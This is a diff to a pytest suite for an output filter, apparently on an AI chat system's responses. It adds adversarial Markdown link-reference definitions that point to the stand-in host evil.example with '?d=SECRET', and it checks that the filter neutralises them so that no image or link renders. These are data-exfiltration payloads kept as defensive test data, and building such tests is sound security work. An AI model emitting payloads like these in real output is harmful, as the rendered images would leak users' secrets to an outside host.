@@ -4,6 +4,7 @@ import random
 import re
 
 import pytest
+from markdown_it import MarkdownIt
 
 from app.core.fallback import NOT_FOUND
 from app.core.output_filter import OutputFilter, Verdict
@@ -68,6 +69,15 @@ ADVERSARIAL = [
     "<" + "t" * 1500 + "> [1]",
     "plain text with no special characters at all, only words and 3 numbers 4 5 6",
     "",
+    # a definition after a quote, list marker or numbered marker is still a definition
+    "> [1]: //evil.example/p.png?d=SECRET\n\nSee ![1] and [1].",
+    "- [1]: //evil.example/p.png?d=SECRET\n\n![1][1] [1]",
+    "1. [1]: //evil.example/p.png\n\n![1] [1]",
+    "> > [1]: //evil.example/p.png\n> - [2]: //evil.example/q\n![2] [1] [2]",
+    "\t[1]: //evil.example/p.png\n\n![1] [1]",
+    "text  \n[1]: //evil.example/p.png\n![1] [1]",
+    "*[1]: //evil.example/p.png*\n![1] [1]",
+    "> [9]: //evil.example/p.png\n![9] [1]",
 ]
 
 
@@ -105,6 +115,7 @@ FORBIDDEN_AFTER_FILTERING = [
     re.compile(r"www\.[a-z]", re.IGNORECASE),
     re.compile(r"<[a-zA-Z/!?]"),
     re.compile(r"\]\("),
+    re.compile(r"\]:"),  # a definition starts with "]:" wherever it sits; the filter spaces it out
     # a link reference definition: a bracketed label (no brackets inside, not blank), then a colon
     re.compile(r"^ {0,3}\[[^\[\]\n]*[^\[\]\s][^\[\]\n]*\]:", re.MULTILINE),
 ]
@@ -466,3 +477,53 @@ def test_a_line_that_starts_a_definition_only_after_removals_is_defused() -> Non
 
 def test_a_stray_bracket_followed_by_a_colon_gets_a_space() -> None:
     assert filtered("[note]: see below") == "[note] : see below"
+
+
+CITATION_DEFINITIONS = [
+    "> [1]: //evil.example/p.png?d=SECRET\n\nSee ![1] and [1].",
+    "- [1]: //evil.example/p.png?d=SECRET\n\n![1][1] [1]",
+    "1. [1]: //evil.example/p.png\n\n![1] [1]",
+    "> > [1]: //evil.example/p.png\n> - [2]: //evil.example/q\n![2] [1] [2]",
+    "\t[1]: //evil.example/p.png\n\n![1] [1]",
+    "   [1]: //evil.example/p.png\n\n![1] [1]",
+    "text  \n[1]: //evil.example/p.png\n![1] [1]",
+    "* * [1]: //evil.example/p.png\n![1] [1]",
+    "[1]: <//evil.example/p.png>\n![1] [1]",
+    "[1]:\n//evil.example/p.png\n![1] [1]",
+]
+
+
+@pytest.mark.parametrize("text", CITATION_DEFINITIONS)
+def test_a_citation_label_never_becomes_a_link_definition_wherever_it_sits(text: str) -> None:
+    rng = random.Random(7)
+    for pieces in (list(text), [text], random_chunks(text, rng), random_chunks(text, rng)):
+        output, _ = run(pieces)
+
+        assert "]:" not in output, f"a definition survived in {output!r}"
+
+
+def renders_a_remote_resource(markdown: str) -> bool:
+    """CommonMark's reading: does the text make an image or a link that points anywhere?"""
+    for token in MarkdownIt("commonmark").parse(markdown):
+        for child in token.children or []:
+            if child.type == "image" or (child.type == "link_open" and child.attrGet("href")):
+                return True
+    return False
+
+
+@pytest.mark.parametrize("text", [*ADVERSARIAL, *CITATION_DEFINITIONS, *JOIN_ATTACKS])
+def test_a_commonmark_renderer_finds_no_image_or_link_in_the_filtered_text(text: str) -> None:
+    output, _ = run([text])
+
+    assert not renders_a_remote_resource(output), f"{output!r} still renders a link or image"
+
+
+def test_a_commonmark_renderer_finds_no_image_or_link_in_fuzzed_filtered_text() -> None:
+    rng = random.Random(20261116)
+    for _ in range(1500):
+        text = "".join(rng.choice(FUZZ_PIECES) for _ in range(rng.randint(0, 40)))
+        output, output_filter = run([text])
+        if output_filter.verdict is Verdict.CANARY_LEAKED:
+            continue
+
+        assert not renders_a_remote_resource(output), f"{text!r} -> {output!r}"
